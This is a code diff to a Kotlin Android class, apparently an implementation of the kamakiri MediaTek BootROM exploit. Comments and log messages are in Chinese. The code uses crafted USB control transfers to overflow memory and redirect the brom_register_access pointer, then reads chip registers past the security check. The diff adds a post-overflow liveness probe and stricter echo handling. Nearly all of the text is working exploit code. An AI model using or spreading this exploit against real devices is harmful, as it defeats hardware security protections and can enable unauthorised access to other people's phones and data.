@@ -65,7 +65,7 @@ class Kamakiri(private val conn: UsbDeviceConnection, private val port: AndroidU
             val a = le32(addr)
             System.arraycopy(a, 0, buf, 8, 4)
             val w = conn.controlTransfer(0x21, 0x20, 0, 0, buf, 0, 12, 2000)
-            if (addr == REG_PTR + 5) log("溢出写 addr=0x%X → w=$w".format(addr))
+            lastOverflowWrite = w
             // GET_DESCRIPTOR 会 STALL —— 这是触发点，之后必须清 STALL，否则后续 bulk 全 -1
             val g = conn.controlTransfer(0x80, 0x06, 0x02FF, 0, ByteArray(9), 0, 9, 2000)
             if (addr == REG_PTR + 5) log("触发 GET_DESCRIPTOR → g=$g")
@@ -76,10 +76,27 @@ class Kamakiri(private val conn: UsbDeviceConnection, private val port: AndroidU
     }
 
     /** 两组溢出，把 brom_register_access 的入口指针指向我们的栈数据 */
+    private var lastOverflowWrite = 0
+
     private fun armDa(addr: Int) {
         for (i in 0..2) kamakiri2(REG_PTR + 5 + i)          // +5,+6,+7
         if (addr < 0x40) for (i in 0..3) kamakiri2(REG_PTR - 2 - i)   // -2..-5
         else for (i in 0..2) kamakiri2(REG_PTR - 2 - i)              // -2,-3,-4
+        port.clearHalt(port.outEndpointAddress())
+        port.clearHalt(port.inEndpointAddress())
+        Thread.sleep(50)
+        log("[K] 溢出组完成，最后一次 SET_LINE_CODING 返回 $lastOverflowWrite")
+    }
+
+    /** 溢出后探活：0xFD 是否还正常 */
+    fun probeAfterOverflow(): Int? {
+        return try {
+            port.write(byteArrayOf(0xFD.toByte()))
+            val r = port.readSome(5, 1500)
+            val code = if (r.size >= 3) ((r[1].toInt() and 0xFF) shl 8) or (r[2].toInt() and 0xFF) else -1
+            log("[K] 溢出后 0xFD → ${r.size}B ${r.joinToString("") { "%02X".format(it) }} (芯片码 0x%04X)".format(code))
+            if (r.isEmpty()) null else code
+        } catch (e: Exception) { log("[K] 0xFD 探活异常: ${e.message}"); null }
     }
 
     /** 0xDA 寄存器读写（mode 0=读 1=写） */
@@ -87,8 +104,9 @@ class Kamakiri(private val conn: UsbDeviceConnection, private val port: AndroidU
         return try {
             port.write(byteArrayOf(0xDA.toByte()))
             val ech = port.readByteOrNull()
-            val ev = (ech?.toInt() ?: -1) and 0xFF
-            if (ev != 0xDA) { log("0xDA echo=$ev（期望 0xDA）"); if (ev < 0) return null }
+            if (ech == null) { log("[K] 0xDA 无回显（被安全策略挡）"); return null }
+            val ev = ech.toInt() and 0xFF
+            if (ev != 0xDA) { log("[K] 0xDA 回显异常 0x%02X".format(ev)); return null }
             fun echo32(v: Int): Boolean {
                 port.write(be32(v))
                 val r = port.readExact(4)
@@ -124,6 +142,7 @@ class Kamakiri(private val conn: UsbDeviceConnection, private val port: AndroidU
     fun read32(addr: Int): Int? {
         warmup()
         armDa(addr)
+        probeAfterOverflow()
         val a = if (addr < 0x40) addr else addr - 0x40
         val d = regAccess(a, 4, null, 0) ?: return null
         return le32At(d, 0)
